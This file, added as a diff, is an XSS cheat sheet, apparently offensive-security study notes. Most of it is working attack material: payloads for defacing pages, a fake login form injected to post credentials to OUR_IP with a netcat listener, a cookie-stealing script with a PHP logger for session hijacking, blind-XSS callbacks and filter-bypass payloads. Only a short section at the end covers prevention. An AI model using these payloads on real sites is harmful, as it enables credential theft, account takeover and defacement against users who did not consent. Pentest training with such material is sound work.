@@ -1,0 +1,196 @@
+==================================================================
+CROSS-SITE SCRIPTING (XSS) -- CHEAT SHEET
+Stored | Reflected | DOM -- defacing, phishing, session hijacking
+==================================================================
+
+
+##################################################################
+# 1. XSS TYPES -- KEY DIFFERENCES
+##################################################################
+
+Stored (Persistent)
+  - Payload saved in DB, fires for EVERY visitor automatically
+  - Most dangerous -- affects all users, persists through refreshes
+  - Find in: comment boxes, forum posts, profile fields, chat
+
+Reflected (Non-Persistent)
+  - Payload is in the URL, reflected back in the response once
+  - Requires tricking a victim into clicking a crafted URL
+  - Find in: search boxes, error messages, URL parameters
+
+DOM-based
+  - Processed entirely by CLIENT-SIDE JavaScript
+  - Payload usually in the URL hash (#) -- never reaches the server
+  - Identified by sink functions: document.write(), innerHTML,
+    outerHTML, element.src, eval(), setTimeout(), location.href
+  - Test: view source vs Inspect Element -- DOM XSS only appears in
+    Inspect Element (after JS runs), not in raw source
+
+
+##################################################################
+# 2. BASIC TESTING PAYLOADS
+##################################################################
+
+<script>alert(window.origin)</script>
+# Classic confirm -- window.origin shows the page URL in the alert,
+# confirming which context the XSS fires in (not just 'alert(1)')
+
+<plaintext>
+# Stops HTML rendering -- everything after appears as raw text.
+# Instant visual confirmation that input reaches the HTML output.
+
+<script>print()</script>
+# Opens the print dialog -- rarely filtered, good fallback
+
+<img src=x onerror=alert(1)>
+# Event-based -- fires even when <script> tags are blocked
+
+<svg onload=alert(1)>
+# SVG-based -- useful when HTML is stripped but SVG isn't
+
+# When input lands INSIDE an HTML attribute (value="INPUT"):
+'"><script>alert(1)</script>
+# Close the quote, close the tag, then inject
+
+# When inside a JS string (var x = 'INPUT'):
+';alert(1)//
+# Close the string, inject JS, comment out the rest
+
+# When inside an href attribute:
+javascript:alert(1)
+# javascript: URI executes when user clicks the link
+
+
+##################################################################
+# 3. XSS DISCOVERY
+##################################################################
+
+# Manual -- inspect output context first (Ctrl+U for source)
+# Then craft a payload matching that specific context
+
+# Automated with ffuf:
+ffuf -w /opt/useful/seclists/Fuzzing/XSS/XSS-Jhaddix.txt:FUZZ \
+  -u 'http://target/?param=FUZZ' -fs SIZE
+
+# Good XSS wordlists (in SecLists/Fuzzing/XSS/):
+# XSS-Jhaddix.txt          -- best all-rounder
+# XSS-BruteLogic.txt       -- good for filter bypass
+# XSS-Reflected-XSS.txt    -- context-specific
+
+
+##################################################################
+# 4. DEFACING (Stored XSS -- affects all visitors)
+##################################################################
+
+<script>document.body.style.background='#141d2b'</script>
+# Change background colour
+
+<script>document.body.background='https://attacker.com/bg.jpg'</script>
+# Set a background image
+
+<script>document.title='Hacked'</script>
+# Change browser tab title
+
+<script>document.getElementsByTagName('body')[0].innerHTML='<center><h1>Defaced</h1></center>'</script>
+# Replace entire page body content
+
+document.getElementById('content').innerHTML='New content here'
+# Replace a specific element (use Inspect Element to find the ID)
+
+
+##################################################################
+# 5. PHISHING -- INJECTING A FAKE LOGIN FORM
+##################################################################
+
+# Full payload -- inject as the vulnerable parameter value:
+document.write('<h3>Please login to continue</h3><form action=http://OUR_IP><input type="text" name="username" placeholder="Username"><input type="password" name="password" placeholder="Password"><input type="submit" value="Login"></form>');
+
+# Catch credentials in netcat:
+sudo nc -lvnp 80
+# Output: GET /?username=admin&password=s3cr3t HTTP/1.1
+
+# To remove the original content first:
+document.querySelector('#main-content').remove();
+# Or use innerHTML on the parent to wipe it before writing the form
+
+
+##################################################################
+# 6. SESSION HIJACKING
+##################################################################
+
+# Step 1: script.js (host this on your server)
+new Image().src='http://OUR_IP/index.php?c='+document.cookie;
+
+# Step 2: XSS payload (loads the script from your server)
+<script src=http://OUR_IP/script.js></script>
+
+# Step 3: index.php (logs incoming cookies to a file)
+<?php
+if (isset($_GET['c'])) {
+    $file = fopen("cookies.txt", "a+");
+    fputs($file, "IP: ".$_SERVER['REMOTE_ADDR']." Cookie: ".urldecode($_GET['c'])."\n");
+    fclose($file);
+}
+?>
+
+# Step 4: use the stolen cookie
+# DevTools -> Application/Storage -> Cookies -> add Name=Value -> refresh
+# OR: document.cookie = "PHPSESSID=STOLEN_VALUE" in browser console
+
+
+##################################################################
+# 7. BLIND XSS -- WHEN YOU CAN'T SEE THE OUTPUT
+##################################################################
+
+# Use case: input goes to an admin panel, support ticket, log viewer
+# You can't see the XSS fire directly, so load a remote script
+
+# Payload -- one per field, use fieldname in the URL to identify which fires:
+<script src=http://OUR_IP/username></script>
+<script src=http://OUR_IP/email></script>
+<script src=http://OUR_IP/message></script>
+
+# Start a server to catch the callback:
+sudo php -S 0.0.0.0:80
+# Output: [..] "GET /email HTTP/1.1" -- tells you 'email' field is vulnerable
+
+# Then inject the real cookie stealer in that field:
+<script src=http://OUR_IP/script.js></script>
+
+
+##################################################################
+# 8. FILTER BYPASS PAYLOADS
+##################################################################
+
+# When <script> is blocked:
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+<input autofocus onfocus=alert(1)>
+<iframe src="javascript:alert(1)">
+
+# When quotes are filtered:
+<img src=x onerror=alert(1)>          # No quotes needed
+<script>eval(atob('YWxlcnQoMSk='))</script>  # Base64 encode the payload
+
+# When spaces are filtered:
+<img/src=x/onerror=alert(1)>          # Use / as separator
+<svg%09onload=alert(1)>                # URL-encoded tab
+
+# When parentheses are filtered:
+<img src=x onerror="alert`1`">        # Template literals instead
+
+
+##################################################################
+# 9. PREVENTION REFERENCE
+##################################################################
+
+Output encoding    -> Encode < > & " ' before inserting ANY user input into HTML
+Input validation   -> Whitelist expected formats, reject others
+Content-Security-Policy -> HTTP header restricting script execution
+HttpOnly cookie    -> document.cookie returns nothing -- blocks session theft
+WAF                -> Layered protection, not a standalone fix
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
